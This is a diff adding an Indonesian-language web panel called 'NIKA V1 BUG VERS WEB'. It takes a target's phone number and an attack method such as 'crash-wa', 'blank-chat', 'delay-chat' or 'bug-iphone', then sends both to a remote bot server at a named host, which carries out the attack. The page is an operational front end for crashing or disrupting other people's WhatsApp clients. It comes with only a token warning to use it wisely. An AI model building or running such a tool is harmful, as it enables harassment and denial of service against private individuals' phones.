@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>NIKA V1 BUG VERS WEB</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #111;
+      color: #fff;
+      text-align: center;
+      padding: 20px;
+    }
+    .card {
+      background: #222;
+      padding: 20px;
+      border-radius: 12px;
+      display: inline-block;
+      width: 350px;
+    }
+    input, select, button {
+      width: 100%;
+      padding: 10px;
+      margin: 8px 0;
+      border-radius: 6px;
+      border: none;
+      font-size: 14px;
+    }
+    button {
+      background: #0f0;
+      color: #000;
+      font-weight: bold;
+      cursor: pointer;
+    }
+    button:hover {
+      background: #0c0;
+    }
+    .msg {
+      margin-top: 10px;
+      font-size: 14px;
+    }
+  </style>
+</head>
+<body>
+  <h1>⌯⌲ NIKA V1 BUG VERS WEB</h1>
+  <div class="card">
+    <label>Masukan Nomor Target</label>
+    <input type="text" id="nomor" placeholder="628XXXXXXXXX">
+
+    <label>Pilih Metode Bug</label>
+    <select id="metode">
+      <option value="crash-wa">.crash-wa</option>
+      <option value="blank-chat">.blank-chat</option>
+      <option value="delay-chat">.delay-chat</option>
+      <option value="invisible-bug">.invisible-bug</option>
+      <option value="bug-iphone">.bug-iphone</option>
+    </select>
+
+    <button onclick="kirimBug()">KIRIM</button>
+    <button onclick="cekStatus()">CEK STATUS BOT</button>
+
+    <div class="msg" id="msg"></div>
+  </div>
+
+  <p style="margin-top:20px; font-size:12px; color:#aaa;">
+    ⚠️ Gunakan Fitur Bug Dengan Baik Dan Bijak. Jangan asal bug orang sembarangan!
+  </p>
+
+  <script>
+    const API_BASE = "http://penxzy.wannprivate.my.id:1366";
+
+    async function kirimBug() {
+      const nomor = document.getElementById("nomor").value.trim();
+      const metode = document.getElementById("metode").value;
+      const msgBox = document.getElementById("msg");
+
+      if (!nomor) {
+        msgBox.innerHTML = "❌ Nomor target wajib diisi!";
+        msgBox.style.color = "red";
+        return;
+      }
+
+      msgBox.innerHTML = "⏳ Mengirim...";
+      msgBox.style.color = "yellow";
+
+      try {
+        const res = await fetch(`${API_BASE}/api/command`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ nomor, metode })
+        });
+        const data = await res.json();
+
+        if (data.ok) {
+          msgBox.innerHTML = "✅ " + data.msg;
+          msgBox.style.color = "lightgreen";
+        } else {
+          msgBox.innerHTML = "❌ Gagal: " + (data.msg || data.error);
+          msgBox.style.color = "red";
+        }
+      } catch (e) {
+        msgBox.innerHTML = "⚠️ Error: " + e.message;
+        msgBox.style.color = "red";
+      }
+    }
+
+    async function cekStatus() {
+      const msgBox = document.getElementById("msg");
+      msgBox.innerHTML = "⏳ Mengecek status bot...";
+      msgBox.style.color = "yellow";
+
+      try {
+        const res = await fetch(`${API_BASE}/api/status`);
+        const data = await res.json();
+
+        if (data.ok) {
+          msgBox.innerHTML = "✅ " + data.msg;
+          msgBox.style.color = "lightgreen";
+        } else {
+          msgBox.innerHTML = "❌ Bot tidak aktif.";
+          msgBox.style.color = "red";
+        }
+      } catch (e) {
+        msgBox.innerHTML = "⚠️ Error: " + e.message;
+        msgBox.style.color = "red";
+      }
+    }
+  </script>
+</body>
+    </html>
+  
